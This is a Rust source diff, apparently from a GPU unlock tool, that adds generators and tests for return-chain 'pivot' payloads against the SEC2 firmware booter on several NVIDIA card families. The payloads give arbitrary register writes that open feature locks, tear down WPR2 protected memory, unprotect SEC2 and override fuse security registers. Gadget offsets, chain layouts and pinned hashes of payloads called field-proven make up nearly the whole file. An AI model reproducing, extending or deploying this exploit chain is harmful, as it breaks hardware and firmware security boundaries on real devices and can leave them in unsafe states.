+    (0x0BBD4, 0x00000000),
+    (0x0BBD8, 0x00000000),
+    (0x0BBDC, 0x00200000),
+    (0x0BBE4, 0x000010AA),
+    (0x0BBEC, 0x00000000),
+    (0x0BBF0, 0x00000000),
+    (0x0BBF4, 0x00000000),
+    (0x0BBF8, 0x0008E12C),
+    (0x0BC00, 0x00001F89),
+    (0x0BC04, 0x00000000),
+    (0x0BC08, 0x00000000),
+    (0x0BC0C, 0x00000004),
+    (0x0BC14, 0x000010AA),
+    (0x0BC1C, 0x00000000),
+    (0x0BC20, 0x00000000),
+    (0x0BC24, 0x00000000),
+    (0x0BC28, 0x0008E11C),
+    (0x0BC30, 0x00001F89),
+    (0x0BC34, 0x00000000),
+    (0x0BC38, 0x00000000),
+    (0x0BC3C, 0x00000000),
+    (0x0BC44, 0x000010AA),
+    (0x0BC4C, 0x00000000),
+    (0x0BC50, 0x00000000),
+    (0x0BC54, 0x00000000),
+    (0x0BC58, 0x001FA828),
+    (0x0BC60, 0x00001F89),
+    (0x0BC64, 0x00000000),
+    (0x0BC68, 0x00000000),
+    (0x0BC6C, 0x000000FF),
+    (0x0BC74, 0x000010AA),
+    (0x0BC7C, 0x00000000),
+    (0x0BC80, 0x00000000),
+    (0x0BC84, 0x00000000),
+    (0x0BC88, 0x008403C4),
+    (0x0BC90, 0x00001F89),
+    (0x0BC94, 0x00000000),
+    (0x0BC98, 0x00000000),
+    (0x0BC9C, 0x1FFFFE00),
+    (0x0BCA4, 0x000010AA),
+    (0x0BCAC, 0x00000000),
+    (0x0BCB0, 0x00000000),
+    (0x0BCB4, 0x00000000),
+    (0x0BCB8, 0x001FA824),
+    (0x0BCC0, 0x00001F89),
+    (0x0BCC4, 0x00000000),
+    (0x0BCC8, 0x00000000),
+    (0x0BCCC, 0x000000FF),
+    (0x0BCD4, 0x000010AA),
+    (0x0BCDC, 0x00000000),
+    (0x0BCE0, 0x00000000),
+    (0x0BCE4, 0x00000000),
+    (0x0BCE8, 0x008403C4),
+    (0x0BCF0, 0x00001F89),
+    (0x0BCF4, 0x00000000),
+    (0x0BCF8, 0x00000000),
+    (0x0BCFC, 0x00000000),
+    (0x0BD04, 0x000010AA),
+    (0x0BD08, 0x000005FF),
+    (0x0BD0C, 0x00000000),
+    (0x0BD10, 0x00000000),
+    (0x0BD14, 0x00000000),
+    (0x0BD18, 0x00008E18),
+    (0x0BD1C, 0x000000C2),
+    (0x0BD20, 0x00000000),
+    (0x0BD24, 0x00000000),
+    (0x0BD2C, 0x00000D27),
+    (0x0BD30, 0x00000000),
+    (0x0BD34, 0x00000000),
+    (0x0BD38, 0x00000000),
+    (0x0BD3C, 0x00000000),
+    (0x0BD40, 0x00000000),
+    (0x0BD44, 0x00000000),
+    (0x0BD48, 0x00000000),
+    (0x0BD54, 0x00000000),
+    (0x0BD58, 0x00000000),
+    (0x0BD5C, 0x00000000),
+    (0x0BD60, 0x00000000),
+    (0x0BD68, 0x00001CDD),
+    (0x0BD6C, 0x00007C43),
+    (0x0F910, 0x00003988),
+    (0x0F940, 0x00001D62),
+    (0x0F944, 0x00000000),
+    (0x0F94C, 0x00000CC8),
+    (0x0F950, 0x00000000),
+    (0x0F954, 0x00000000),
+    (0x0F958, 0x00000000),
+    (0x0F95C, 0xFFFFFFFF),
+    (0x0F968, 0x00000000),
+    (0x0F96C, 0x00000000),
+    (0x0F970, 0x00000000),
+    (0x0F974, 0x00409650),
+    (0x0F97C, 0x00001F89),
+    (0x0F980, 0x00000000),
+    (0x0F984, 0x00000000),
+    (0x0F988, 0x88888888),
+    (0x0F990, 0x000010AA),
+    (0x0F998, 0x00007D34),
+    (0x0F99C, 0x00000000),
+    (0x0F9A0, 0x00000000),
+    (0x0F9A4, 0x00409664),
+    (0x0F9AC, 0x00001F89),
+    (0x0F9B0, 0x00000000),
+    (0x0F9B4, 0x00000000),
+    (0x0F9B8, 0x00000000),
+    (0x0F9C0, 0x000010AA),
+    (0x0F9C4, 0x000005FF),
+    (0x0F9C8, 0x0000C100),
+    (0x0F9CC, 0x00000000),
+    (0x0F9D0, 0x00000000),
+    (0x0F9D4, 0x00000000),
+    (0x0F9D8, 0x00000000),
+    (0x0F9DC, 0x00000000),
+    (0x0F9E0, 0x00000000),
+    (0x0F9E8, 0x000064EC),
+];
+
+/// The CMP50 secondary-stack write slots: (value_off, addr_off) pairs - the
+/// 10 field-proven positions in the golden layout (sig offsets). The user's
+/// writes fill these in order; unused slots become no-op writes to the PBUS
+/// software scratch (0x1480 <- 0xCBD) - a harmless software register.
+pub const PIVOT_SECONDARY_SLOTS: [(u32, u32); 10] = [
+    (0x00BB20, 0x00BB38), (0x00BB4C, 0x00BB68), (0x00BB7C, 0x00BB98),
+    (0x00BBAC, 0x00BBC8), (0x00BBDC, 0x00BBF8), (0x00BC0C, 0x00BC28),
+    (0x00BC3C, 0x00BC58), (0x00BC6C, 0x00BC88), (0x00BC9C, 0x00BCB8),
+    (0x00BCCC, 0x00BCE8),
+];
+
+/// One secondary-stack walk pitch (0x30 bytes), offsets relative to the
+/// unit's value slot. Every word is dual-purpose: the [+0x00/+0x04/+0x08]
+/// triple also serves as the previous unit's write-frame cargo/pad/pc
+/// slots - the walk reads the same words in two roles (replay-decoded
+/// grammar, pivot-attempts README). [+0x10..+0x18] are the addr-frame pop
+/// slots, [+0x28/+0x2C] the write-frame r2/r1 slots.
+pub const PIVOT_UNIT_TEMPLATE: [(u32, u32); 12] = [
+    (0x00, 0), // VALUE (patched per write)
+    (0x04, 0xCBD), // value-frame pad / token-loop filler
+    (0x08, 0x10AA), // write-frame pc (0x10AA writer)
+    (0x0C, 0xCBD), // write-tail pc -> token loop
+    (0x10, 0),
+    (0x14, 0),
+    (0x18, 0),
+    (0x1C, 0), // ADDR (patched per write)
+    (0x20, 0xCBD),
+    (0x24, 0x1F89), // addr-frame pc -> form-args
+    (0x28, 0), // write-frame r2 slot
+    (0x2C, 0), // write-frame r1 slot
+];
+/// First extended pitch (V11 = V10 + 0x30); pitches continue every 0x30.
+/// NOT 0xBD00: the stock layout's last pitch ends at V10+0x34, and the
+/// end-of-chain block only starts at V10+0x30 - the off-by-4 phase shift
+/// was the >10 splice failure mode (pc took a value word).
+pub const PIVOT_PITCH_V11: u32 = 0xBCFC;
+/// The stock end-of-chain block [start, end): last write-frame r0slot/pad/
+/// pc (V10+0x30/+0x34/+0x38), the 0x5FF pop7 tail-pc word, the pop7 frame,
+/// the 0xD27 bootstrap pc into the booter's real epilogue and the park
+/// words. Moved wholesale when the chain extends past the 10 stock slots.
+pub const PIVOT_END_BLOCK: (u32, u32) = (0xBCFC, 0xBD70);
+/// Secondary-chain capacity: pitches V11..V_N with the moved end block
+/// still clear of the primary window at 0xF910: V_N + 0x30 + 0x74 <=
+/// 0xF910 => 0x30*(N-11) <= 0x3B70 => N <= 328.
+pub const PIVOT_MAX_WRITES: usize = 328;
+
+/// The CMP50 architecture with a parameterized secondary write chain: the
+/// golden prologue/window verbatim (FEAT PLM open + SS0 arm fixed as the
+/// unlock prefix), the user's (addr, value) writes in the 10 field-proven
+/// secondary slots (unused slots = no-op PBUS scratch writes), the golden
+/// cleanup tail verbatim. The WPR2 HI-clear + LO-restore-cold pair is
+/// slot-native here - directly relevant to the TU11x handoff question
+/// (#246/#280).
+///
+/// Chains beyond the 10 stock slots continue on the replay-decoded pitch
+/// grid (0x30 units from V11 = 0xBCFC) with the end-of-chain block
+/// relocated below the primary window; the interp chain-replay verifies
+/// the splice end-to-end (write order + cleanup + park identical to the
+/// golden walk). Byte-identical to the field-proven layout for <=10.
+pub fn synth_pivot_writes(writes: &[(u32, u32)]) -> Vec<u8> {
+    assert!(
+        writes.len() <= PIVOT_MAX_WRITES,
+        "cmp50 secondary capacity is {} writes (10 stock slots + extended pitches below the 0xF910 window)",
+        PIVOT_MAX_WRITES
+    );
+    let mut p = synth_pivot();
+    let noop: (u32, u32) = (0x0000_1480, 0x0000_0CBD);
+    let mut word = |p: &mut Vec<u8>, off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "cmp50 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    for (i, slot) in PIVOT_SECONDARY_SLOTS.iter().enumerate() {
+        let (addr, value) = writes.get(i).copied().unwrap_or(noop);
+        for (off, v) in [(slot.0, value), (slot.1, addr)] {
+            word(&mut p, off, v);
+        }
+    }
+    if writes.len() <= PIVOT_SECONDARY_SLOTS.len() {
+        return p;
+    }
+    // Extend: move the end-of-chain block up first (copy_within is a
+    // memmove - the range overlaps for small deltas), then lay the pitch
+    // templates over the vacated span. The last pitch abuts the moved
+    // block exactly (its write-frame cargo/pad/pc are the block's first
+    // three words).
+    let n = writes.len() as u32;
+    let delta = 0x30 * (n - 10);
+    let (b0, b1) = (PIVOT_END_BLOCK.0 as usize, PIVOT_END_BLOCK.1 as usize);
+    p.copy_within(b0..b1, b0 + delta as usize);
+    for k in 11..=n {
+        let v = PIVOT_PITCH_V11 + 0x30 * (k - 11);
+        let (addr, value) = writes[(k - 1) as usize];
+        for (off, tv) in PIVOT_UNIT_TEMPLATE {
+            let wv = match off {
+                0x00 => value,
+                0x1C => addr,
+                _ => tv,
+            };
+            word(&mut p, v + off, wv);
+        }
+    }
+    p
+}
+
+/// The field-proven 10-write no-close chain (the attempt7/8 H: payload,
+/// sha256 2036fd08...): SS1 arm, WPR2 HI clear + LO restore to the stock
+/// cold value, SEC2 unprotect x2, five SW_SCRATCH depth markers
+/// (0xC0DE0001-5 @0x1488-0x1498) - and deliberately NO FEAT relock tail:
+/// the door-open form both driver stacks accepted on the TU106 bench.
+/// The FEAT PLM open + SS0 arm ride in the fixed window prefix.
+pub const PIVOT_TENW_NOCLOSE: [(u32, u32); 10] = [
+    (0x40966C, 0x0000_0008),
+    (0x1FA828, 0x0000_0000),
+    (0x1FA824, 0x1FFF_FE00),
+    (0x8403C4, 0x0000_00FF),
+    (0x8403C4, 0x0000_00FF),
+    (0x001488, 0xC0DE_0001),
+    (0x00148C, 0xC0DE_0002),
+    (0x001490, 0xC0DE_0003),
+    (0x001494, 0xC0DE_0004),
+    (0x001498, 0xC0DE_0005),
+];
+
+pub fn synth_pivot_10w_noclose() -> Vec<u8> {
+    synth_pivot_writes(&PIVOT_TENW_NOCLOSE)
+}
+
+/// The depth-validator chain: the field-proven no-close prefix rides slots
+/// 1-10 verbatim, then `count`-10 cycle writes to ONE known-safe register
+/// (default the PBUS software scratch 0x1480 - the loader's own canary
+/// register, stateless and host-readback-proven) alternating through
+/// `period` distinct values `base + ((j + phase) mod period)`. The final
+/// readback encodes how deep the walk got: full traversal = base +
+/// ((count-10-1 + phase) mod period); a mid-chain death leaves the residue
+/// of the last successful write - two runs at phases 0 and period/2 give
+/// the death position modulo 2*period (CRT). Values are pure cargo data
+/// (the walk never executes them), so any u32 pattern is safe; the same-
+/// address repeat is field-proven (the stock chain writes 0x8403c4 twice).
+pub fn pivot_cycle_writes(
+    count: usize,
+    period: u32,
+    phase: u32,
+    base: u32,
+    target: u32,
+) -> Vec<(u32, u32)> {
+    assert!((11..=PIVOT_MAX_WRITES).contains(&count), "cycle count {count} outside 11..={PIVOT_MAX_WRITES}");
+    assert!(period >= 2, "cycle period must be >= 2 (distinguishable deaths)");
+    assert!(
+        base.checked_add(period - 1).is_some(),
+        "cycle value range overflows u32"
+    );
+    let mut w = PIVOT_TENW_NOCLOSE.to_vec();
+    for j in 0..(count - 10) {
+        w.push((target, base.wrapping_add((j as u32 + phase) % period)));
+    }
+    w
+}
+
+/// The value the safe register must read back after a full traversal.
+pub fn pivot_cycle_expected(count: usize, period: u32, phase: u32, base: u32) -> u32 {
+    base.wrapping_add((count as u32 - 11 + phase) % period)
+}
+
+/// GA102 base-pivot capacity: writes[0] (the PLM flip, in-window) + up to
+/// 58 secondary pitches. Interp-proven 2026-11-30 (capacity bisect): 59
+/// walks fully green (grid + cleanup + park); 60 dies at write[0] — unit
+/// 59's tail word (payload 0xF980) clobbers the writer-1 splice route at
+/// 0xF978; 62 panics the image bound. The earlier "capacity 75" claim was
+/// a unit-count miscalculation and is retracted.
+pub const GA102_PIVOT_MAX_WRITES: usize = 59;
+
+/// GA102 depth validator: the PLM flip prefix (the write also unlocks the
+/// card, so the instrument doubles as a real payload) + `count - 1` cycle
+/// writes to the safe register riding the base-pivot secondary grid. Same
+/// value grammar as the tu102 validator, base default 0xC0DE_2000 (the
+/// +0x1000 offset keeps GA102 witness readbacks distinguishable from the
+/// TU106 bench's 0xC0DE_1000-class residues in a shared ssdiag log).
+pub fn ga102_pivot_cycle_writes(
+    count: usize,
+    period: u32,
+    phase: u32,
+    base: u32,
+    target: u32,
+) -> Vec<(u32, u32)> {
+    assert!(
+        (3..=GA102_PIVOT_MAX_WRITES).contains(&count),
+        "cycle count {count} outside 3..={GA102_PIVOT_MAX_WRITES} (PLM flip + >=2 secondary pitches)"
+    );
+    assert!(period >= 2, "cycle period must be >= 2 (distinguishable deaths)");
+    assert!(
+        base.checked_add(period - 1).is_some(),
+        "cycle value range overflows u32"
+    );
+    let mut w = vec![(0x823804, 0xffff_ffff)];
+    for j in 0..(count - 1) {
+        w.push((target, base.wrapping_add((j as u32 + phase) % period)));
+    }
+    w
+}
+
+/// The value the GA102 safe register must read back after a full traversal.
+pub fn ga102_pivot_cycle_expected(count: usize, period: u32, phase: u32, base: u32) -> u32 {
+    base.wrapping_add((count as u32 - 2 + phase) % period)
+}
+
+/// The field-proven CMP50 stockflow payload, byte-for-byte (fill 0xCBD +
+/// PIVOT_STOCKFLOW_WORDS). sha256 0c65b775... = the bytes that unlocked the
+/// TU106 bench in pivot attempt 5.
+pub fn synth_pivot() -> Vec<u8> {
+    let mut p = vec![0u8; V67_SIZE];
+    for chunk in p.chunks_exact_mut(4) {
+        chunk.copy_from_slice(&0xCBDu32.to_le_bytes());
+    }
+    for (off, v) in PIVOT_STOCKFLOW_WORDS {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "cmp50 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    }
+    p
+}
+
 pub const FAMILIES: [&str; 4] = ["tu102", "tu11x", "ga102", "ad102"];
 
 /// Stock AD102 mailbox marker (the Ada four-write payload verdict).
@@ -326,22 +1207,33 @@ pub fn write_budget(family: &str) -> usize {
             let g = Geometry::tu102();
             ((g.tail_base - g.chain_base) / g.stride) as usize
         }
-        "ga102" => 1, // the 19-word put-list carries exactly one write
+        "ga102" => 1, // the plain path = the golden put-list; multi-write = the gate lanes (see budget_table)
         "ad102" => 4, // the 25-word put-list carries exactly four writes
         _ => 0,
     }
 }
 
-/// Human-readable per-die budget table (printed on budget refusal).
+/// Human-readable per-die budget table (printed on budget refusal). The
+/// ga102 gate lanes are all FIELD-PROVEN on the 3060 bench 2026-11-30
+/// (attempts B1-B6, docs/evidence/tu106-1f07/ga102-bench/).
 pub fn budget_table() -> String {
-    FAMILIES
+    let mut t = FAMILIES
         .iter()
         .map(|f| {
             let n = write_budget(f);
-            format!("  {f}: {} {}", n, if n == 1 { "write" } else { "writes" })
+            format!("  {f}: {} {} (plain --writes)", n, if n == 1 { "write" } else { "writes" })
         })
         .collect::<Vec<_>>()
-        .join("\n")
+        .join("\n");
+    t.push_str("\n  ga102 gate lanes (FIELD-PROVEN, GA106 bench 2026-11-30):");
+    t.push_str("\n    --gate pivot  2..=59 writes (writes[0] = the PLM flip fixed; 2 = the in-window splice, 3+ = the base-pivot grid; 59/59 delivered, WITNESS 0xc0de2019)");
+    t.push_str("\n    --gate six    1..=6 writes (free-form A/V, repeat-last padded; 6/6 delivered, canary a=0xc0de00a5 b=0xc0de00a4)");
+    t.push_str("\n    --gate pivot-cycle 3..=59 (the depth validator: single-target mod-32 witness)");
+    t.push_str("\n    >59 writes on ga102 = a second-base-pivot design step (not built)");
+    t.push_str("\n  tu11x gate lanes:");
+    t.push_str("\n    --gate six    1..=6 writes (replay-green on TU116 plaintext, FIELD-UNPROVEN - no TU11x silicon round yet)");
+    t.push_str("\n    pivot         census-closed: no mov-sp carrier (stockflow impossible), no big-imm hop, every negative-imm net stride odd (-0x27/-1/+15) - docs/pivot-research.md");
+    t
 }
 
 /// Gate preset "ss": the stock per-family unlock write chains. Each list
@@ -362,6 +1254,92 @@ pub fn preset_ss(family: &str) -> Option<Vec<(u32, u32)>> {
         ]),
         _ => None,
     }
+}
+
+/// Gate preset "restore-ga102": the maximal-restore chain for the no-FLR
+/// handoff experiment (the 3060 bench, 2026-11-30). Restores every
+/// PL0-readable register the loader SAMPLEs back to its cold value,
+/// EXCEPT the unlock triad (FEAT_PLM/SS0/SS1 stay at the unlock values)
+/// and the dynamic/read-only registers (0x823808/0x823824 vary per boot;
+/// FEAT_READOUT_0/1 are mirrors; FUSE_VER is OTP; the link-training regs
+/// vary). The cold values = the bench card's own B1 SAMPLE (10de:2504);
+/// other cards regenerate from their own sample output. The fuse-window
+/// path is PLM-immune (the flip proved it), so the restores land
+/// regardless of door state - the door-smashing is structural, not a
+/// step. WPR2 teardown = the tail (the no-FLR blocker: the legacy
+/// driver rejects a preexisting WPR2 with STATUS_INSUFFICIENT_RESOURCES).
+/// One witness write after the PLM flip marks the chain in CANARY-PRE.
+/// 46 writes <= the 59-write base-pivot budget.
+pub fn preset_restore_ga102() -> Vec<(u32, u32)> {
+    vec![
+        (0x8238_04, 0xffff_ffff), // the unlock: FEAT PLM flip (kept open)
+        (0x1480, 0xc0de_00f1),    // restore-chain witness (CANARY-PRE reads it)
+        // ---- the no-FLR blocker teardown FIRST (write it while the fuse
+        // window's path is pristine: the B2/B6 pair proved WPR2 writes
+        // stick early; in the 46-write chain with the restores BEFORE the
+        // teardown, the WPR2 pair was the only miss - the MMU_LOCK /
+        // fuse-space restores in between are the suspected interferers) ----
+        (0x1fa8_28, 0x0000_0000), // WPR2 HI clear (disable first)
+        (0x1fa8_24, 0x1fff_fe00), // WPR2 LO restore-cold
+        // ---- the B1 SAMPLE cold values (10de:2504, stable across boots) ----
+        (0x1181_28, 0x0000_8b8f), // GFW_PLM
+        (0x1182_34, 0x0000_03ff), // GFW_SCRATCH
+        (0x1180_fc, 0x2010_11bf), // PGC6_BSI_SCRATCH15 (handoff state)
+        (0x1fa7_c8, 0x0045_cb8f), // MMU_PLM
+        (0x1fa8_2c, 0x0010_0000), // MMU_LOCK_LO
+        (0x1fa8_30, 0x02ef_fff0), // MMU_LOCK_HI
+        (0x8203_f0, 0x0000_0000), // FUSE_OPT_FEAT_OVR_DISABLE
+        (0x8200_40, 0x0000_0001), // FUSE_EN_SW_OVERRIDE
+        (0x8200_fc, 0xffff_ffff), // FUSE_SS_PLM
+        (0x8203_8c, 0x0000_0001), // SECURE_FEAT_OVR_QUADRO_WR
+        (0x8202_24, 0x0000_0000), // FUSE_SS_DP
+        (0x8205_9c, 0x0000_0000), // FUSE_SS_FFMA
+        (0x8207_d4, 0x0000_0000), // FUSE_SS_FMLA16
+        (0x8207_d8, 0x0000_0001), // FUSE_SS_FMLA32
+        (0x8207_dc, 0x0000_0000), // FUSE_SS_IMLA0
+        (0x8207_e0, 0x0000_0000), // FUSE_SS_IMLA1
+        (0x8207_e4, 0x0000_0000), // FUSE_SS_IMLA2
+        (0x8207_e8, 0x0000_0000), // FUSE_SS_IMLA3
+        (0x8207_ec, 0x0000_0001), // FUSE_SS_IMLA4
+        (0x8238_00, 0xffff_ff8f), // FEAT row0
+        (0x8238_0c, 0x0088_8888), // FEAT_OVR_ECC
+        (0x8238_10, 0x002a_aaaa), // FEAT_OVR_ECC_1
+        (0x5042_04, 0x0000_0005), // SM_ISSUE_RATE_MODIFIER
+        (0x8872_4, 0x0000_0028),  // CYA
+        (0x88dc_c, 0x8000_0008),  // CFG
+        (0x88ff_4, 0xffff_ff8f),  // XVE_PLM
+        (0x88bb_c, 0x0007_fc00),  // BAR1_CAP_MIRROR
+        (0x1fa7_c4, 0x0004_cb8f), // WPR_PLM
+        (0x1fa7_cc, 0x0004_cb8f), // WPRCFG_PLM
+        (0x9a01_48, 0xffff_ff0f), // FBPA_PLM
+        (0x8e1b_0, 0xffff_ff8f),  // XP3G PLM0
+        (0x8e1b_c, 0xffff_ffcf),  // XP3G PLMC
+        (0x8e11_0, 0x0000_0000),  // XP3G OVR0
+        (0x8e12_0, 0x0000_0000),  // XP3G VAL0
+        (0x8841_c, 0x2036_0500),  // LNK MISC_1
+        (0x8861_0, 0x0000_1001),  // LNK VSEC_HIER
+        (0x8872_c, 0x0000_0000),  // LNK LTSSM_KICK
+        (0x8c04_0, 0x8000_5800),  // LNK LINK_CONFIG_0
+        (0x8c2c_0, 0x0000_0001),  // LNK CYA_DISG2
+        (0x8238_28, 0x0000_0000), // FEAT row
+        (0x8238_2c, 0x0000_0008), // FEAT row
+        (0x823b_00, 0x0000_4b8f), // FEAT PL2 gate (cold)
+        // ---- the falcon reset tail: synthesize the FLR's falcon cleanup ----
+        // the legacy driver's StartDevice chokes on the SEC2/GSP remnants
+        // (SEC2_MBOX0=0x15, the booter IMEM/DMEM, the FWSEC image) - the
+        // ENG_RESET pulses clear IMEM/DMEM/mailboxes/halt state, leaving
+        // both falcons fresh (the post-FLR shape the driver accepts: the
+        // AUTH-POST reads after the loader's own resets show CPUCTL=0x10
+        // and MBOX=0). THE SEC2 PULSE MUST BE THE ABSOLUTE LAST WRITE:
+        // the SEC2 is the executor and the pulse kills the walk. The
+        // ENG_RESET bit self-clears (the AUTH-SCAN reads it as 0).
+        (0x8400_40, 0x0000_0000), // SEC2 MBOX0 clear (the 0x15 stage remnant)
+        (0x8400_44, 0x0000_0000), // SEC2 MBOX1 clear
+        (0x1100_40, 0x0000_0000), // GSP MBOX0 clear
+        (0x1100_44, 0x0000_0000), // GSP MBOX1 clear
+        (0x1103_c0, 0x0000_0001), // GSP ENG_RESET pulse (clears the FWSEC image)
+        (0x8403_c0, 0x0000_0001), // SEC2 ENG_RESET pulse (clears the booter; THE FINAL ACT)
+    ]
 }
 
 /// Gate preset "bar1": the AD102 BAR1-size construction (gpu-unlock-bar1).
@@ -485,6 +1463,153 @@ mod tests {
         assert_eq!(write_budget("ga102"), 1);
         assert_eq!(write_budget("ad102"), 4);
         assert_eq!(write_budget("gb20x"), 0); // no SEC2 carrier, not a family
+    }
+
+    #[test]
+    fn pivot_golden_writes_reproduce_the_field_proven_payload() {
+        // the golden's own 10 secondary writes through the parameterized
+        // path must reproduce the field-proven bytes exactly.
+        let writes: Vec<(u32, u32)> = [
+            (0x40966Cu32, 8u32),
+            (0x409650, 0xffff_ff8f),
+            (0x8e1b0, 0xffff_ffff),
+            (0x8e110, 1),
+            (0x8e12c, 0x20_0000),
+            (0x8e11c, 4),
+            (0x1fa828, 0),
+            (0x8403c4, 0xff),
+            (0x1fa824, 0x1ffffe00),
+            (0x8403c4, 0xff),
+        ]
+        .iter()
+        .copied()
+        .collect();
+        let p = synth_pivot_writes(&writes);
+        assert_eq!(p.len(), V67_SIZE);
+        assert_eq!(
+            sha256_hex(&p),
+            "0c65b775219e08b9b6851e77cfa603d4d2f971e8d778942382dbd94fa57f770b"
+        );
+    }
+
+    #[test]
+    fn pivot_shorter_chain_fills_noop_scratch_writes() {
+        // fewer writes: the unused secondary slots become no-op writes to
+        // the PBUS software scratch (0x1480 <- 0xCBD) - harmless by
+        // construction (the loader's own canary register).
+        let writes = vec![(0x40966Cu32, 8u32)];
+        let p = synth_pivot_writes(&writes);
+        let word = |off: usize| -> u32 {
+            u32::from_le_bytes(p[off..off + 4].try_into().unwrap())
+        };
+        // slot 0 carries the user write
+        assert_eq!(word(0xBB20), 8);
+        assert_eq!(word(0xBB38), 0x40966C);
+        // slot 1 carries the no-op filler
+        assert_eq!(word(0xBB4C), 0xCBD);
+        assert_eq!(word(0xBB68), 0x1480);
+    }
+
+    #[test]
+    fn pivot_accepts_an_eleven_write_chain_on_the_pitch_grid() {
+        // the >10 splice: pitch V11 lands at V10+0x30 = 0xBCFC (NOT 0xBD00 -
+        // the off-by-4 phase shift was the first splice failure mode: the pc
+        // consumed the value word), the end-of-chain block moves +0x30, and
+        // W10's entry pc (0x10AA @0xBD04) survives as pitch V11's [+0x08].
+        let writes = vec![(0x1480u32, 0u32); 11]; // (addr=0x1480, value=0)
+        let p = synth_pivot_writes(&writes);
+        assert_eq!(p.len(), V67_SIZE);
+        let word = |off: usize| -> u32 {
+            u32::from_le_bytes(p[off..off + 4].try_into().unwrap())
+        };
+        // pitch V11 at 0xBCFC: value/addr slots carry write #11 (the no-op)
+        assert_eq!(word(0xBCFC), 0);
+        assert_eq!(word(0xBD18), 0x1480);
+        // the template's structural words
+        assert_eq!(word(0xBD04), 0x10AA); // W10 entry pc (dual-role [+0x08])
+        assert_eq!(word(0xBD20), 0x1F89); // addr-frame pc
+        // the end-of-chain block moved +0x30: pop7 frame regs + bootstrap
+        assert_eq!(word(0xBD38), 0x5FF); // tail-pc word (was 0xBD08)
+        assert_eq!(word(0xBD48), 0x8E18); // pop7 r3 slot (was 0xBD18)
+        assert_eq!(word(0xBD5C), 0xD27); // bootstrap pc (was 0xBD2C)
+        assert_eq!(word(0xBD9C), 0x7C43); // park gadget (was 0xBD6C)
+    }
+
+    #[test]
+    #[should_panic(expected = "capacity is 328")]
+    fn pivot_rejects_chains_past_the_window_bound() {
+        let writes = vec![(0x1480u32, 0u32); PIVOT_MAX_WRITES + 1];
+        let _ = synth_pivot_writes(&writes);
+    }
+
+    #[test]
+    fn pivot_cycle_chain_encodes_the_depth_residue() {
+        // 150 writes: the proven prefix + 140 cycle writes at period 32;
+        // the expected final readback is the residue of the LAST write
+        let w = pivot_cycle_writes(150, 32, 0, 0xC0DE_1000, 0x1480);
+        assert_eq!(w.len(), 150);
+        // prefix verbatim
+        assert_eq!(w[0], (0x40966C, 8));
+        assert_eq!(w[9], (0x1498, 0xC0DE_0005));
+        // the cycle: j=0..140, value = 0xC0DE1000 + (j mod 32)
+        assert_eq!(w[10], (0x1480, 0xC0DE_1000));
+        assert_eq!(w[42], (0x1480, 0xC0DE_1000)); // j=32 -> residue 0
+        assert_eq!(w[149], (0x1480, 0xC0DE_100B)); // j=139 -> 139 mod 32 = 11
+        assert_eq!(pivot_cycle_expected(150, 32, 0, 0xC0DE_1000), 0xC0DE_100B);
+        // a phase shift slides the residue: phase 16 -> final residue
+        // (139+16) mod 32 = 27
+        assert_eq!(
+            pivot_cycle_expected(150, 32, 16, 0xC0DE_1000),
+            0xC0DE_101B
+        );
+    }
+
+    #[test]
+    #[should_panic(expected = "outside 11..=")]
+    fn pivot_cycle_rejects_sub_prefix_counts() {
+        let _ = pivot_cycle_writes(10, 32, 0, 0xC0DE_1000, 0x1480);
+    }
+
+    #[test]
+    fn pivot_10w_noclose_reproduces_the_field_artifact() {
+        // sha256 2036fd08... = the H: payload that passed BOTH driver stacks
+        // on the TU106 bench (attempt7 GSP-ON, attempt8 legacy GSP-OFF,
+        // docs/evidence/tu106-1f07/pivot-attempts/) - the no-close form,
+        // pinned as a generator golden.
+        let p = synth_pivot_10w_noclose();
+        assert_eq!(p.len(), V67_SIZE);
+        assert_eq!(
+            sha256_hex(&p),
+            "2036fd081317de844db041607a63a7ee79cf8a1acad1039d74a90a42e57e5421"
+        );
+    }
+
+    #[test]
+    fn pivot_reproduces_the_field_proven_payload() {
+        // sha256 0c65b775... = the bytes that unlocked the TU106 bench in
+        // pivot attempt 5 (docs/evidence/tu106-1f07/pivot-attempts/
+        // attempt5-l3-cmp50-SUCCESS.log) - the pivot architecture's proof
+        // payload, pinned as a generator golden.
+        let p = synth_pivot();
+        assert_eq!(p.len(), V67_SIZE);
+        assert_eq!(sha256_hex(&p), "0c65b775219e08b9b6851e77cfa603d4d2f971e8d778942382dbd94fa57f770b");
+    }
+
+    #[test]
+    fn every_preset_emits_exactly_v67_size() {
+        // the field lesson from the 256000-byte generator bug (attempt-5
+        // staging): the loader's size gate (EInval) is the backstop, the
+        // generator must never need it.
+        let geo = Geometry::tu102();
+        assert_eq!(synth(&preset_ss("tu102").unwrap(), &geo).len(), V67_SIZE);
+        assert_eq!(synth(&preset_ss("tu11x").unwrap(), &Geometry::tu11x()).len(), V67_SIZE);
+        assert_eq!(synth_ga102(&preset_ss("ga102").unwrap()).len(), V67_SIZE);
+        assert_eq!(synth_ad102(&preset_ss("ad102").unwrap(), MARKER_AD102).len(), V67_SIZE);
+        assert_eq!(synth_pivot().len(), V67_SIZE);
+        let (w, _) = preset_bar1(64).unwrap();
+        assert_eq!(synth_ad102(&w, MARKER_AD102_BAR1).len(), V67_SIZE);
+        assert_eq!(synth_pivot().len(), V67_SIZE);
+        assert_eq!(synth_pivot_10w_noclose().len(), V67_SIZE);
     }
 
     #[test]
